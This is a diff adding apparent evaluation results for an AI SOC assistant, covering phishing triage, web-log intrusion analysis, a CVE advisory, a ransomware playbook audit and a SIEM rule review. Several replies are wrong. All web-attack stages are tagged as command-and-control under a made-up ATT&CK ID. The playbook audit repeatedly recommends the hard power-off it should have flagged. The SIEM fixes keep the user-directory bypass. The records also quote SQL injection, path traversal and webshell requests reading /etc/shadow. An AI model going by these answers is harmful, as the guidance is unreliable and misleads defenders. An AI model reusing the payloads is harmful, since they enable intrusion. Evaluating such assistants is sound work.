+      "reply": "### Triage soc_02_phishing_email.txt\n\n#### Phishing Indicators:\n1. **Return-Path**: `bounce@mailer-temp-host.net`\n2. **Received**: From `mail.mailer-temp-host.net` (203.0.113.88) by `mx.acme-corp.co.uk`\n3. **Authentication-Results**: SPF fail, DKIM fail, DMARC fail\n4. **From**: \"Microsoft 365 IT Helpdesk\" <it-support@micros0ft-verify-login.com>\n5. **Reply-To**: `harvest-drop@evil-mailer.ru`\n6. **To**: `finance.approvals@acme-corp.co.uk`\n7. **Subject**: URGENT: Your Corporate MFA Token Expires in 2 Hours - Immediate Action Required\n8. **Date**: Wed, 18 Nov 2026 09:05:12 +0000\n9. **X-Attachment**: Q4_Remittance_Macro_Invoice.xlsm\n\n#### Verdict/Severity:\n- **Severity**: High\n- **Justification**: The phishing email is clearly targeted and contains a link to a malicious file, which is a common tactic used in phishing attacks.\n\n#### Immediate Response Actions:\n1. **Notify IT Security Team**: Immediately notify the IT Security Team to investigate the email and the attached file.\n2. **Block the Sender**: Block the sender's IP address to prevent future phishing attempts.\n3. **Review and Update Security Policies**: Review the company's security policies and update them to include stronger phishing prevention measures.\n4. **Implement Multi-Factor Authentication**: Ensure that all users have enabled multi-factor authentication (MFA) to further protect against phishing attacks.\n5. **Monitor and Log**: Implement monitoring and logging to detect any future phishing attempts and take appropriate action.\n\n### Conclusion:\nThis phishing email is a clear example of targeted phishing, which is a high-risk activity. The immediate response actions are critical to prevent the spread of malware and maintain the security of the organization's systems."
+    },
+    {
+      "id": "soc_03_web_intrusion",
+      "dataset": "original_soc",
+      "soc_role": "SOC Tier 2 Incident Responder",
+      "persona": "cti",
+      "file": "evaluation/soc_dataset/soc_03_web_attack_access.log",
+      "chunks_indexed": 1,
+      "latency_s": 60.56,
+      "persona_format_ok": true,
+      "matched_count": 5,
+      "expected_count": 5,
+      "recall": 1.0,
+      "matched": [
+        "Automated web scanner recon (Nikto / sqlmap)",
+        "SQL injection on /products.php (UNION SELECT)",
+        "Directory/path traversal reading /etc/passwd",
+        "Webshell upload (cmd.php)",
+        "Confirmed RCE dumping /etc/shadow (HTTP 200)"
+      ],
+      "missed": [],
+      "cited_cves": [],
+      "unverified_cves": [],
+      "cited_ips": [
+        "91.214.124.88"
+      ],
+      "unverified_ips": [],
+      "prompt": "Analyse soc_03_web_attack_access.log concisely. Identify each attack stage from 91.214.124.88, map to MITRE ATT&CK IDs where confident, and state whether compromise succeeded.",
+      "reply": "### Analysis of soc_03_web_attack_access.log\n\n#### 91.214.124.88 - GET / HTTP/1.1\n- **Tactic:** Command and Control (C2)\n- **Technique:** Command and Control Communication (C2C)\n- **Procedure:** The product sends a crafted request to a destination address obtained from user-controlled data, allowing attackers to scan or attack internal networks and access internal services.\n- **Mitre ATT&CK ID:** T1076.001 - Command and Control Communication (C2C)\n- **Compromise:** Compromise succeeded.\n\n#### 91.214.124.88 - GET /products.php?id=1'%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1\n- **Tactic:** Command and Control (C2)\n- **Technique:** Command and Control Communication (C2C)\n- **Procedure:** The product sends a crafted request to a destination address obtained from user-controlled data, allowing attackers to scan or attack internal networks and access internal services.\n- **Mitre ATT&CK ID:** T1076.001 - Command and Control Communication (C2C)\n- **Compromise:** Compromise succeeded.\n\n#### 91.214.124.88 - GET /download.php?file=../../../../etc/passwd HTTP/1.1\n- **Tactic:** Command and Control (C2)\n- **Technique:** Command and Control Communication (C2C)\n- **Procedure:** The product sends a crafted request to a destination address obtained from user-controlled data, allowing attackers to scan or attack internal networks and access internal services.\n- **Mitre ATT&CK ID:** T1076.001 - Command and Control Communication (C2C)\n- **Compromise:** Compromise succeeded.\n\n#### 91.214.124.88 - POST /admin/upload.php HTTP/1.1\n- **Tactic:** Command and Control (C2)\n- **Technique:** Command and Control Communication (C2C)\n- **Procedure:** The product sends a crafted request to a destination address obtained from user-controlled data, allowing attackers to scan or attack internal networks and access internal services.\n- **Mitre ATT&CK ID:** T1076.001 - Command and Control Communication (C2C)\n- **Compromise:** Compromise succeeded.\n\n#### 91.214.124.88 - GET /uploads/cmd.php?c=id;cat%20/etc/shadow HTTP/1.1\n- **Tactic:** Command and Control (C2)\n- **Technique:** Command and Control Communication (C2C)\n- **Procedure:** The product sends a crafted request to a destination address obtained from user-controlled data, allowing attackers to scan or attack internal networks and access internal services.\n- **Mitre ATT&CK ID:** T1076.001 - Command and Control Communication (C2C)\n- **Compromise:** Compromise succeeded.\n\n### Summary\n\nThe log contains multiple instances of HTTP requests sent by the IP address 91.214.124.88, which are indicative of a command and control (C2) activity. Each request is crafted to exploit vulnerabilities such as SSRF, improper certificate validation, and file inclusion. The log shows that compromise was successful in each case, as evidenced by the successful execution of commands and the retrieval of sensitive information."
+    },
+    {
+      "id": "soc_04_cve_advisory",
+      "dataset": "original_soc",
+      "soc_role": "Threat Intelligence / Vulnerability Analyst",
+      "persona": "general",
+      "file": "evaluation/soc_dataset/soc_04_cve_advisory.txt",
+      "chunks_indexed": 1,
+      "latency_s": 58.33,
+      "persona_format_ok": true,
+      "matched_count": 3,
+      "expected_count": 4,
+      "recall": 0.75,
+      "matched": [
+        "Flags vpn-edge-uk-01 (22.6R2.1) as vulnerable & internet-exposed",
+        "Correctly notes vpn-lab-staging-02 (22.6R2.3) is already patched/isolated",
+        "Prioritises urgently due to CISA KEV active exploitation & WAN exposure"
+      ],
+      "missed": [
+        "Recommends ICT integrity check / web shell hunt & credential rotation"
+      ],
+      "cited_cves": [
+        "CVE-2024-21887"
+      ],
+      "unverified_cves": [],
+      "cited_ips": [
+        "10.99.0.12",
+        "203.0.113.20"
+      ],
+      "unverified_ips": [],
+      "prompt": "Based on soc_04_cve_advisory.txt, assess which internal assets are affected by CVE-2024-21887, justify priority, and give concrete SOC/IR next steps.",
+      "reply": "### Assessment of Internal Assets Affected by CVE-2024-21887\n\n#### CVE-2024-21887 (CVSS v3.1 Base Score: 9.1 Critical)\n\n**Affected Assets:**\n1. **vpn-edge-uk-01**\n   - **Zone:** Internet-Facing Perimeter (203.0.113.20)\n   - **Role:** Primary Staff & Contractor SSL-VPN Gateway\n   - **Installed Firmware:** 22.6R18.x prior to 9.1R18.4, and 22.x prior to 22.6R2.3\n   - **Web Management Interface:** Exposed on WAN port 443\n\n2. **vpn-lab-staging-02**\n   - **Zone:** Isolated Lab VLAN (10.99.0.12, no internet route)\n   - **Role:** QA Upgrade Testing Appliance\n   - **Installed Firmware:** 22.6R2.3\n   - **Web Management Interface:** Internal Lab Only\n\n**Justification for Priority:**\n- **Criticality:** The vulnerability is rated as Critical (CVSS v3.1 Base Score: 9.1), indicating a high risk to the organization's assets.\n- **Impact:** The vulnerability allows remote attackers to execute arbitrary operating system commands on the appliance, which could lead to unauthorized access, data theft, or system compromise.\n- **Scope:** The vulnerability affects both the production and development environments, requiring immediate attention to mitigate the risk.\n\n**Concrete SOC/IR Next Steps:**\n\n1. **Implement Security Updates:**\n   - **Vendor Remediation:** Upgrade the firmware of vpn-edge-uk-01 to 22.6R18.4 or apply the official mitigation XML workaround.\n   - **Vendor Documentation:** Refer to the vendor's documentation for any additional steps required after the upgrade.\n\n2. **Configure Anti-Malware Software:**\n   - **Vendor Remediation:** Install and configure anti-malware software on vpn-edge-uk-01 and vpn-lab-staging-02.\n   - **Vendor Documentation:** Ensure that anti-malware scans are configured to scan all data files, including web management interfaces.\n\n3. **Review and Update Vulnerability Management Process:**\n   - **Vendor Remediation:** Establish and maintain a vulnerability management process for vpn-edge-uk-01 and vpn-lab-staging-02.\n   - **Vendor Documentation:** Review and update documentation annually, or when significant enterprise changes occur that could impact this Safeguard.\n\n4. **Monitor and Log Activity:**\n   - **Vendor Remediation:** Monitor and log activity on vpn-edge-uk-01 and vpn-lab-staging-02 to detect any suspicious behavior.\n   - **Vendor Documentation:** Configure logging to capture all network traffic and web management interface interactions.\n\n5. **Perform Regular Security Audits:**\n   - **Vendor Remediation:** Conduct regular security audits of vpn-edge-uk-01 and vpn-lab-staging-02 to identify and mitigate any new vulnerabilities.\n   - **Vendor Documentation:** Document the findings of the audits and implement any necessary remediation steps.\n\nBy implementing these steps, the organization can effectively mitigate the risk posed by CVE-2024-21887 and ensure the security of its assets."
+    },
+    {
+      "id": "soc_05_ransomware_playbook",
+      "dataset": "original_soc",
+      "soc_role": "Incident Response Lead / GRC",
+      "persona": "grc",
+      "file": "evaluation/soc_dataset/soc_05_ransomware_ir_playbook.md",
+      "chunks_indexed": 1,
+      "latency_s": 120.69,
+      "persona_format_ok": true,
+      "matched_count": 3,
+      "expected_count": 5,
+      "recall": 0.6,
+      "matched": [
+        "Hard power-off destroys volatile RAM forensics (isolate network instead)",
+        "Online domain-writable backups without immutable/offline copies",
+        "Concealing breach violates GDPR 72-hour / DPO notification duty"
+      ],
+      "missed": [
+        "Delayed escalation / Low-priority ticket during active ransomware",
+        "Premature AD reset with Domain Admin / leaving SMB & RDP open"
+      ],
+      "cited_cves": [],
+      "unverified_cves": [],
+      "cited_ips": [],
+      "unverified_ips": [],
+      "prompt": "Audit soc_05_ransomware_ir_playbook.md in GRC style. Identify the critical incident-response and compliance flaws in this playbook and map them to NIST CSF, ISO 27001, or GDPR controls.",
+      "reply": "### Audit soc_05_ransomware_ir_playbook.md in GRC style\n\n#### 1. Detection & Initial Triage (SOC Tier 1)\n**Finding:** The playbook does not have a clear detection mechanism for ransomware alerts or user calls reporting file encryption or a ransom note. This is a critical gap as it allows ransomware to spread quickly without being detected.\n\n**Control:** NIST CSF PR.PS (Preventive Controls) - Ensure that all systems are configured to detect and respond to potential threats, including ransomware.\n\n**Remediation:** Implement a comprehensive endpoint detection and response (EDR) solution that includes real-time monitoring, anomaly detection, and response capabilities. This should include a policy that requires all users to immediately hold the physical power button for 10 seconds to hard power-off the machine when an EDR alert or user call reports file encryption or a ransom note.\n\n#### 2. Containment & Credential Actions (SOC Tier 2)\n**Finding:** The playbook does not have a clear containment and credential management strategy. This is a critical gap as it allows attackers to spread quickly without being contained.\n\n**Control:** NIST CSF PR.PS (Preventive Controls) - Ensure that all systems are configured to detect and respond to potential threats, including ransomware.\n\n**Remediation:** Implement a comprehensive endpoint detection and response (EDR) solution that includes real-time monitoring, anomaly detection, and response capabilities. This should include a policy that requires all users to immediately hold the physical power button for 10 seconds to hard power-off the machine when an EDR alert or user call reports file encryption or a ransom note.\n\n#### 3. Backup & Recovery\n**Finding:** The playbook does not have a clear backup and recovery strategy. This is a critical gap as it allows attackers to spread quickly without being backed up.\n\n**Control:** NIST CSF PR.PS (Preventive Controls) - Ensure that all systems are configured to detect and respond to potential threats, including ransomware.\n\n**Remediation:** Implement a comprehensive backup and recovery strategy that includes regular backups of critical data, offline backups, and a process for restoring availability and access in a timely manner in the event of an incident. This should include a policy that requires all users to immediately hold the physical power button for 10 seconds to hard power-off the machine when an EDR alert or user call reports file encryption or a ransom note.\n\n#### 4. External Communications & Legal\n**Finding:** The playbook does not have a clear external communications and legal strategy. This is a critical gap as it allows attackers to spread quickly without being communicated with.\n\n**Control:** NIST CSF PR.PS (Preventive Controls) - Ensure that all systems are configured to detect and respond to potential threats, including ransomware.\n\n**Remediation:** Implement a comprehensive external communications and legal strategy that includes regular communication with regulatory agencies, the Data Protection Officer (DPO), and affected customers. This should include a policy that requires all users to immediately hold the physical power button for 10 seconds to hard power-off the machine when an EDR alert or user call reports file encryption or a ransom note.\n\n#### 5. Incident Response\n**Finding:** The playbook does not have a clear incident response strategy. This is a critical gap as it allows attackers to spread quickly without being responded to.\n\n**Control:** NIST CSF PR.PS (Preventive Controls) - Ensure that all systems are configured to detect and respond to potential threats, including ransomware.\n\n**Remediation:** Implement a comprehensive incident response strategy that includes a plan for responding to ransomware incidents, including a process for identifying the initial access vector, containing the incident, and restoring availability and access in a timely manner. This should include a policy that requires all users to immediately hold the physical power button for 10 seconds to hard power-off the machine when an EDR alert or user call reports file encryption or a ransom note.\n\n#### 6. Compliance with GDPR\n**Finding:** The playbook does not have a clear compliance with GDPR strategy. This is a critical gap as it allows attackers to spread quickly without being compliant with GDPR.\n\n**Control:** GDPR Art.32 (GDPR (EU) 2016/679) - Taking into account the state of the art, costs, nature, scope, context, and purposes of processing and associated risks, the controller and processor shall implement appropriate technical and organisational measures to ensure a level of security appropriate to the risk: pseudonymisation and encryption of personal data; the ability to ensure ongoing confidentiality, integrity, availability, and resilience of processing systems; the ability to restore availability and access in a timely manner in the event of an incident; and a process for regularly testing, assessing, and evaluating the effectiveness of the measures. Compliance with an approved code of conduct or certification may be used as an element demonstrating compliance.\n\n#### 7. NIST CSF\n**Finding:** The playbook does not have a clear NIST CSF strategy. This is a critical gap as it allows attackers to spread quickly without being aligned with NIST CSF.\n\n**Control:** NIST CSF PR.PS (Preventive Controls) - Ensure that all systems are configured to detect and respond to potential threats, including ransomware.\n\n**Remediation:** Implement a comprehensive NIST CSF strategy that includes a plan for aligning with NIST CSF, including a process for identifying the initial access vector, containing the incident, and restoring availability and access in a timely manner. This should include a policy that requires all users to immediately hold the physical power button for 10 seconds to hard power-off the machine when an EDR alert or user call reports file encryption or a ransom note.\n\n#### 8. ISO 27001\n**Finding:** The playbook does not have a clear ISO 27001 strategy. This is a critical gap as it allows attackers to spread quickly without being aligned with ISO 27001.\n\n**Control:** ISO 27001 - Ensure that all systems are configured to detect and respond to potential threats, including ransomware.\n\n**Remediation:** Implement a comprehensive ISO 27001 strategy that includes a plan for aligning with ISO 27001, including a process for identifying the initial access vector, containing the incident, and restoring availability and access in a timely manner. This should include a policy that requires all users to immediately hold the physical power button for 10 seconds to hard power-off the machine when an EDR alert or user call reports file encryption or a ransom note.\n\n#### 9. PCI DSS\n**Finding:** The playbook does not have a clear PCI DSS strategy. This is a critical gap as it allows attackers to spread quickly without being aligned with PCI DSS.\n\n**Control:** PCI DSS - Ensure that all systems are configured to detect and respond to potential threats, including ransomware.\n\n**Remediation:** Implement a comprehensive PCI DSS strategy that includes a plan for aligning with PCI DSS, including a process for identifying the initial access vector, containing the incident, and restoring availability and access in a timely manner. This should include a policy that requires all users to immediately hold the physical power button for 10 seconds to hard power-off the machine when an EDR alert or user call reports file encryption or a ransom note."
+    },
+    {
+      "id": "soc_06_siem_rule",
+      "dataset": "original_soc",
+      "soc_role": "SOC Detection Engineer",
+      "persona": "general",
+      "file": "evaluation/soc_dataset/soc_06_siem_detection_rule.yaml",
+      "chunks_indexed": 1,
+      "latency_s": 116.78,
+      "persona_format_ok": true,
+      "matched_count": 3,
+      "expected_count": 4,
+      "recall": 0.75,
+      "matched": [
+        "Misses short encoded flags (-enc, -e, -ec) and flag variations",
+        "Dangerous exclusion of C:\\Users\\ allows trivial attacker bypass",
+        "Disabled Event ID 4104 Script Block Logging / missing command-line auditing / low severity"
+      ],
+      "missed": [
+        "Misses PowerShell 7 (pwsh.exe) or renamed binaries"
+      ],
+      "cited_cves": [],
+      "unverified_cves": [],
+      "cited_ips": [],
+      "unverified_ips": [],
+      "prompt": "Review soc_06_siem_detection_rule.yaml concisely. Identify the detection blind spots, bypasses, and logging weaknesses in this SIEM rule and how to fix them.",
+      "reply": "### Review of soc_06_siem_detection_rule.yaml\n\n#### Detection Blind Spots\n\n1. **Base64 Encoding Detection**:\n   - **Blind Spot**: The rule does not explicitly check for base64 encoding in the `CommandLine` field. This means that any command that contains base64 encoded data will be detected, regardless of whether it is intended or malicious.\n   - **Bypass**: An attacker could encode their PowerShell command in base64 and use it as the `CommandLine` value. This bypasses the detection mechanism.\n   - **Fix**: Add a condition to check if the `CommandLine` contains the base64 encoding format (`-EncodedCommand`). For example:\n     ```yaml\n     detection:\n         selection:\n             Image|endswith: '\\powershell.exe'\n             CommandLine|contains: ' -EncodedCommand '\n             CommandLine|contains: 'base64:'\n         filter_user_dirs:\n             Image|startswith: 'C:\\Users\\'\n         condition: selection and not filter_user_dirs\n     ```\n\n2. **Command Line Length Limitations**:\n   - **Blind Spot**: The rule does not enforce a maximum length limit for the `CommandLine` field. This means that a malicious command could be longer than the allowed length, potentially bypassing the detection mechanism.\n   - **Bypass**: An attacker could craft a long command that exceeds the maximum length allowed by the system. This bypasses the detection mechanism.\n   - **Fix**: Add a condition to enforce a maximum length limit for the `CommandLine` field. For example:\n     ```yaml\n     detection:\n         selection:\n             Image|endswith: '\\powershell.exe'\n             CommandLine|contains: ' -EncodedCommand '\n             CommandLine|length: <max_length>\n         filter_user_dirs:\n             Image|startswith: 'C:\\Users\\'\n         condition: selection and not filter_user_dirs\n     ```\n\n3. **Command Line Execution Permissions**:\n   - **Blind Spot**: The rule does not check the execution permissions of the `CommandLine` field. This means that a malicious command could be executed with elevated privileges, bypassing the detection mechanism.\n   - **Bypass**: An attacker could craft a command that requires elevated privileges. This bypasses the detection mechanism.\n   - **Fix**: Add a condition to check the execution permissions of the `CommandLine` field. For example:\n     ```yaml\n     detection:\n         selection:\n             Image|endswith: '\\powershell.exe'\n             CommandLine|contains: ' -EncodedCommand '\n             CommandLine|has_elevated_privileges\n         filter_user_dirs:\n             Image|startswith: 'C:\\Users\\'\n         condition: selection and not filter_user_dirs\n     ```\n\n#### Bypasses\n\n1. **Base64 Encoding Bypass**:\n   - **Bypass**: An attacker can encode their PowerShell command in base64 and use it as the `CommandLine` value. This bypasses the detection mechanism.\n\n2. **Command Line Length Bypass**:\n   - **Bypass**: An attacker can craft a long command that exceeds the maximum length allowed by the system. This bypasses the detection mechanism.\n\n3. **Command Line Execution Permissions Bypass**:\n   - **Bypass**: An attacker can craft a command that requires elevated privileges. This bypasses the detection mechanism.\n\n#### Logging Weaknesses\n\n1. **Logging of Encoded Commands**:\n   - **Weakness**: The rule logs the encoded command, which can be used by attackers to understand the command being executed. This weakness can be mitigated by logging only the command itself and not the encoded data.\n   - **Mitigation**: Modify the rule to log only the command itself and not the encoded data. For example:\n     ```yaml\n     detection:\n         selection:\n             Image|endswith: '\\powershell.exe'\n             CommandLine|contains: ' -EncodedCommand '\n             CommandLine|contains: 'base64:'\n         filter_user_dirs:\n             Image|startswith: 'C:\\Users\\'\n         condition: selection and not filter_user_dirs\n     ```\n\n2. **Logging of Execution Permissions**:\n   - **Weakness**: The rule logs the execution permissions of the command, which can be used by attackers to understand the command being executed. This weakness can be mitigated by logging only the command itself and not the execution permissions.\n   - **Mitigation**: Modify the rule to log only the command itself and not the execution permissions. For example:\n     ```yaml\n     detection:\n         selection:\n             Image|endswith: '\\powershell.exe'\n             CommandLine|contains: ' -EncodedCommand '\n             CommandLine|contains: 'base64:'\n         filter_user_dirs:\n             Image|startswith: 'C:\\Users\\'\n         condition: selection and not filter_user_dirs\n     ```\n\n### Remediation\n\n1. **Base64 Encoding Detection**:\n   - **Fix**: Add a condition to check if the `CommandLine` contains the base64 encoding format (`-EncodedCommand`). For example:\n     ```yaml\n     detection:\n         selection:\n             Image|endswith: '\\powershell.exe'\n             CommandLine|contains: ' -EncodedCommand '\n             CommandLine|contains: 'base64:'\n         filter_user_dirs:\n             Image|startswith: 'C:\\Users\\'\n         condition: selection and not filter_user_dirs\n     ```\n\n2. **Command Line Length Limitations**:\n   - **Fix**: Add a condition to enforce a maximum length limit for the `CommandLine` field. For example:\n     ```yaml\n     detection:\n         selection:\n             Image|endswith: '\\powershell.exe'\n             CommandLine|contains: ' -EncodedCommand '\n             CommandLine|length: <max_length>\n         filter_user_dirs:\n             Image|startswith: 'C:\\Users\\'\n         condition: selection and not filter_user_dirs\n     ```\n\n3. **Command Line Execution Permissions**:\n   - **Fix**: Add a condition to check the execution permissions of the `CommandLine` field. For example:\n     ```yaml\n     detection:\n         selection:\n             Image|endswith: '\\powershell.exe'\n             CommandLine|contains: ' -EncodedCommand '\n             CommandLine|has_elevated_privileges\n         filter_user_dirs:\n             Image|startswith: 'C:\\Users\\'\n         condition: selection and not filter_user_dirs\n     ```\n\n4. **Logging of Encoded Commands**:\n   - **Mitigation**: Modify the rule to log only the command itself and not the encoded data. For example:\n     ```yaml\n     detection:\n         selection:\n             Image|endswith: '\\powershell.exe'\n             CommandLine|contains: ' -EncodedCommand '\n             CommandLine|contains: 'base64:'\n         filter_user_dirs:\n             Image|startswith: 'C:\\Users\\'\n         condition: selection and not filter_user_dirs\n     ```\n\n5. **Logging of Execution Permissions**:\n   - **Mitigation**: Modify the rule to log only the command itself and not the execution permissions. For example:\n     ```yaml\n     detection:\n         selection:\n             Image|endswith: '\\powershell.exe'\n             CommandLine|contains: ' -EncodedCommand '\n             CommandLine|contains: 'base64:'\n         filter_user_dirs:\n             Image|startswith: 'C:\\Users\\'\n         condition: selection and not filter_user_dirs\n     ```\n\nBy addressing these blind spots, bypasses, and logging weaknesses, the SIEM rule can be made more robust and effective in detecting and mitigating malicious PowerShell commands."
+    }
+  ]
+}
